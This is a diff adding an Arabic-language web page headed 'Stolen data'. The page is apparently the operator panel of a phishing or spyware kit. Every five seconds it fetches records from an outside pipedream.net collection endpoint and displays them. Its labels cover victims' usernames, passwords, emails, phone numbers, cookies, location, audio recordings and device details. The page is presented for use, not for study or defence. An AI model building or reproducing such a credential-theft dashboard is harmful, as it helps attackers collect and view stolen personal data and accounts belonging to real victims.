@@ -1,0 +1,110 @@
+<!DOCTYPE html>
+<html dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>عرض البيانات</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Segoe UI', Arial, sans-serif;
+            background: #0a0a1a;
+            color: #fff;
+            padding: 20px;
+        }
+        .container {
+            max-width: 800px;
+            margin: 20px auto;
+            background: #1a1a2e;
+            padding: 30px;
+            border-radius: 16px;
+            border: 1px solid #2a2a4a;
+        }
+        h1 { color: #e94560; text-align: center; margin-bottom: 20px; }
+        .card {
+            background: #0f0f20;
+            padding: 15px 20px;
+            border-radius: 10px;
+            margin-bottom: 15px;
+            border-left: 4px solid #e94560;
+        }
+        .card .label { color: #888; font-size: 12px; text-transform: uppercase; }
+        .card .value { color: #fff; font-size: 16px; margin-top: 5px; word-break: break-all; }
+        .status { text-align: center; padding: 10px; border-radius: 8px; margin-bottom: 20px; }
+        .status.success { background: #1a3a1a; color: #4CAF50; }
+        .status.waiting { background: #1a1a2a; color: #888; }
+        .timestamp { color: #555; font-size: 12px; text-align: center; margin-top: 20px; }
+    </style>
+</head>
+<body>
+<div class="container">
+    <h1>📊 البيانات المسروقة</h1>
+    <div id="status" class="status waiting">⏳ في انتظار وصول البيانات...</div>
+    <div id="dataContainer"></div>
+    <div class="timestamp" id="timestamp"></div>
+</div>
+
+<script>
+const SERVER = 'https://eoevodiiaqv36r5.m.pipedream.net';
+
+async function fetchData() {
+    try {
+        const response = await fetch(SERVER);
+        const data = await response.json();
+        if (data) {
+            displayData(data);
+            document.getElementById('status').className = 'status success';
+            document.getElementById('status').textContent = '✅ تم استلام البيانات!';
+            document.getElementById('timestamp').textContent = '🕒 آخر تحديث: ' + new Date().toLocaleString();
+        }
+    } catch (error) {
+        document.getElementById('status').textContent = '⚠️ في انتظار وصول البيانات...';
+    }
+}
+
+function displayData(data) {
+    const container = document.getElementById('dataContainer');
+    container.innerHTML = '';
+    for (const [key, value] of Object.entries(data)) {
+        if (key === 'event_id' || key === 'deployment_id' || key === 'owner_id') continue;
+        const card = document.createElement('div');
+        card.className = 'card';
+        const label = document.createElement('div');
+        label.className = 'label';
+        const labels = {
+            'type': '📌 نوع البيانات',
+            'username': '👤 اسم المستخدم',
+            'password': '🔑 كلمة المرور',
+            'email': '📧 البريد الإلكتروني',
+            'phone': '📱 رقم الهاتف',
+            'ua': '🌐 المتصفح',
+            'os': '📱 نظام التشغيل',
+            'platform': '💻 المنصة',
+            'lang': '🌍 اللغة',
+            'screen': '🖥️ دقة الشاشة',
+            'timezone': '🕐 المنطقة الزمنية',
+            'cookies': '🍪 الكوكيز',
+            'timestamp': '⏰ التوقيت',
+            'referrer': '🔗 المصدر',
+            'url': '🔗 الرابط',
+            'location': '📍 الموقع',
+            'permission': '🔓 الأذونات',
+            'record': '🎤 تسجيل',
+            'device_info': '📱 معلومات الجهاز',
+            'visit': '👁️ زيارة'
+        };
+        label.textContent = labels[key] || key;
+        const valueElement = document.createElement('div');
+        valueElement.className = 'value';
+        valueElement.textContent = typeof value === 'object' ? JSON.stringify(value, null, 2) : value;
+        card.appendChild(label);
+        card.appendChild(valueElement);
+        container.appendChild(card);
+    }
+}
+
+fetchData();
+setInterval(fetchData, 5000);
+</script>
+</body>
+</html>
